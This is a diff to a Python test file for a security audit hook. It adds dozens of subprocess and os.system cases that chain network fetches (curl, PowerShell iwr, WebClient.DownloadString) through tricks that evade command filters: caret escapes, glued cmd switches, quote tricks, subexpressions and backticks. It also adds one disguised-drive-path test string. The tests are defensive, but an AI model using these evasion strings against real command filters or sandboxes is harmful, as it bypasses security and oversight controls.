@@ -5964,12 +5964,13 @@ def test_step718_v2_legacy_evidence_role_aliases_and_inventory_delimiters(tmp_pa
     )
     assert plan_wd.col("word_translation") == 5
 
-    # 5. Colon and slash embedded-drive delimiters in quality-gate inventory sanitizer
+    # 5. Colon, slash, and underscore embedded-drive delimiters in quality-gate inventory sanitizer
     for disguised in (
         "tests/unit/test_a.py::test_x[foo:C:\\Users\\foo]",
         "tests/unit/test_a.py::test_x[foo/C:/Users/foo]",
         "tests/unit/test_a.py::test_x[foo:d:/secret]",
         "tests/unit/test_a.py::test_x[foo/Z:\\bar]",
+        "tests/unit/test_a.py::test_x[foo_C:\\Users\\foo]",
     ):
         assert rqg._is_forbidden_inventory_string(disguised) is True, disguised
         with pytest.raises(ValueError):
@@ -6042,6 +6043,138 @@ def test_step718_live_audit_hook_windows_subprocess_containment(tmp_path: Path):
         )),
         ("popen-str-sh-semicolon-curl", lambda: subprocess.Popen(
             'sh -c "echo ok; curl http://example.com"'
+        )),
+        # Independent audit 20261223161136 remediation controls: F1, F2, F3, F4
+        ("f1-popen-str-cmd-leading-semi-ps", lambda: subprocess.Popen(
+            "cmd.exe /c ;powershell -c iwr http://example.com"
+        )),
+        ("f1-os-system-leading-semi-ps", lambda: os.system(
+            ";powershell -c iwr http://example.com"
+        )),
+        ("f1-popen-shell-true-leading-semi-ps", lambda: subprocess.Popen(
+            ";powershell -c iwr http://example.com", shell=True
+        )),
+        ("f1-popen-str-cmd-and-leading-semi-ps", lambda: subprocess.Popen(
+            "cmd.exe /c echo ok && ;powershell -c iwr http://example.com"
+        )),
+        ("f1-popen-list-cmd-leading-semi-ps", lambda: subprocess.Popen(
+            ["cmd.exe", "/c", ";powershell", "-c", "iwr http://example.com"]
+        )),
+        ("f1-popen-str-cmd-at-semi-ps", lambda: subprocess.Popen(
+            "cmd.exe /c @;powershell -c iwr http://example.com"
+        )),
+        ("f1-popen-str-cmd-quoted-leading-semi-ps", lambda: subprocess.Popen(
+            'cmd.exe /c ";powershell -c iwr http://example.com"'
+        )),
+        ("f1-popen-str-cmd-nested-semi-cmd-caret", lambda: subprocess.Popen(
+            "cmd.exe /c ;cmd.exe /c echo ok ^&^& cu^^rl http://example.com"
+        )),
+        ("f2-popen-str-cmd-caret-dquote-chain", lambda: subprocess.Popen(
+            'cmd.exe /c echo ^" & curl http://example.com'
+        )),
+        ("f2-popen-str-cmd-squote-chain", lambda: subprocess.Popen(
+            "cmd.exe /c echo ' & curl http://example.com"
+        )),
+        ("f2-popen-list-ps-backtick-dquote-chain", lambda: subprocess.Popen(
+            ["powershell.exe", "-c", 'echo `" ; iwr http://example.com']
+        )),
+        ("f3-popen-str-cmd-glued-dc-ps", lambda: subprocess.Popen(
+            "cmd.exe /d/c powershell -c iwr http://example.com"
+        )),
+        ("f3-popen-list-cmd-glued-dc-ps", lambda: subprocess.Popen(
+            ["cmd.exe", "/d/c", "powershell -c iwr http://example.com"]
+        )),
+        ("f3-os-system-glued-dc-ps", lambda: os.system(
+            "cmd /d/c powershell -c iwr http://example.com"
+        )),
+        ("f3-popen-str-cmd-glued-qc-caret", lambda: subprocess.Popen(
+            "cmd.exe /q/c echo ok && cu^rl http://example.com"
+        )),
+        ("f3-popen-str-cmd-glued-sc-caret", lambda: subprocess.Popen(
+            "cmd.exe /s/c echo ok && cu^rl http://example.com"
+        )),
+        ("f3-popen-str-cmd-glued-dk-ps", lambda: subprocess.Popen(
+            "cmd.exe /d/k powershell -c iwr http://example.com"
+        )),
+        ("f4-popen-list-sh-positional-provider", lambda: subprocess.Popen(
+            ["sh", "-c", 'python "$1"', "_", "translate_google.py"]
+        )),
+        ("f4-popen-str-sh-unquoted-trailing-curl", lambda: subprocess.Popen(
+            "sh -c echo ok; curl http://example.com"
+        )),
+        # Independent audit Round 2 (20261223162152) remediation controls: R2-F1..R2-F6
+        ("r2f1-popen-str-cmd-ps-paren-webclient", lambda: subprocess.Popen(
+            "cmd.exe /c powershell -c (New-Object Net.WebClient).DownloadString('http://example.com')"
+        )),
+        ("r2f1-popen-str-cmd-semi-ps-paren-webclient", lambda: subprocess.Popen(
+            "cmd.exe /c ;powershell -c (New-Object Net.WebClient).DownloadString('http://example.com')"
+        )),
+        ("r2f2-popen-str-cmd-slash-r-ps", lambda: subprocess.Popen(
+            "cmd.exe /r powershell -c iwr http://example.com"
+        )),
+        ("r2f2-popen-list-cmd-slash-r-ps", lambda: subprocess.Popen(
+            ["cmd.exe", "/r", "powershell -c iwr http://example.com"]
+        )),
+        ("r2f2-popen-str-cmd-glued-dr-caret", lambda: subprocess.Popen(
+            "cmd.exe /d/r echo ok && cu^rl http://example.com"
+        )),
+        ("r2f2-os-system-cmd-slash-r-ps", lambda: os.system(
+            "cmd /r powershell -c iwr http://example.com"
+        )),
+        ("r2f3-popen-str-cmd-backslash-dquote-curl", lambda: subprocess.Popen(
+            r'cmd.exe /c echo "C:\" & curl http://example.com'
+        )),
+        ("r2f3-os-system-backslash-dquote-curl", lambda: os.system(
+            r'echo "C:\" & curl http://example.com'
+        )),
+        ("r2f3-os-system-backslash-dquote-ps", lambda: os.system(
+            r'echo "C:\" && powershell -c iwr http://example.com'
+        )),
+        ("r2f3-popen-list-ps-backslash-dquote-iwr", lambda: subprocess.Popen(
+            ["powershell.exe", "-c", r'echo "C:\" ; iwr http://example.com']
+        )),
+        ("r2f3-popen-str-cmd-ps-backslash-dquote-iwr", lambda: subprocess.Popen(
+            r'cmd.exe /c powershell -c echo "C:\" ; iwr http://example.com'
+        )),
+        ("r2f3-popen-list-sh-escaped-bs-dquote-curl", lambda: subprocess.Popen(
+            ["sh", "-c", r'echo "\\" ; curl http://example.com']
+        )),
+        ("r2f4-os-system-cmd-nospace-slash-c-ps", lambda: os.system(
+            "cmd/c powershell -c iwr http://example.com"
+        )),
+        ("r2f4-popen-shell-true-cmd-nospace-ps", lambda: subprocess.Popen(
+            "cmd/c powershell -c iwr http://example.com", shell=True
+        )),
+        ("r2f4-os-system-ps-nospace-slash-c-iwr", lambda: os.system(
+            "powershell/c iwr http://example.com"
+        )),
+        ("r2f5-popen-list-ps-dquote-subexpr-iwr", lambda: subprocess.Popen(
+            ["powershell.exe", "-c", 'echo "$(iwr http://example.com)"']
+        )),
+        ("r2f5-popen-list-ps-dquote-subexpr-curl", lambda: subprocess.Popen(
+            ["powershell.exe", "-c", 'echo "$(curl http://example.com)"']
+        )),
+        ("r2f5-popen-list-sh-dquote-subexpr-curl", lambda: subprocess.Popen(
+            ["sh", "-c", 'echo "$(curl http://example.com)"']
+        )),
+        ("r2f6-popen-str-ps-escaped-dquote-squote-iwr", lambda: subprocess.Popen(
+            r"""powershell -c echo \"'\" ; iwr http://example.com"""
+        )),
+        # Independent audit Round 3 (20261223162911) remediation controls: R3-F1, R3-F2
+        ("r3f1-popen-str-cmd-if-paren-ps", lambda: subprocess.Popen(
+            "cmd.exe /c if 1==1 (powershell -c iwr http://example.com)"
+        )),
+        ("r3f1-os-system-if-paren-ps", lambda: os.system(
+            "if 1==1 (powershell -c iwr http://example.com)"
+        )),
+        ("r3f1-popen-str-cmd-for-paren-ps", lambda: subprocess.Popen(
+            "cmd.exe /c for /l %i in (1,1,1) do (powershell -c iwr http://example.com)"
+        )),
+        ("r3f2-popen-list-sh-dquote-backtick-curl", lambda: subprocess.Popen(
+            ["sh", "-c", 'echo "`curl http://example.com`"']
+        )),
+        ("r3f2-popen-list-sh-unquoted-backtick-curl", lambda: subprocess.Popen(
+            ["sh", "-c", "echo `curl http://example.com`"]
         )),
     ]
 
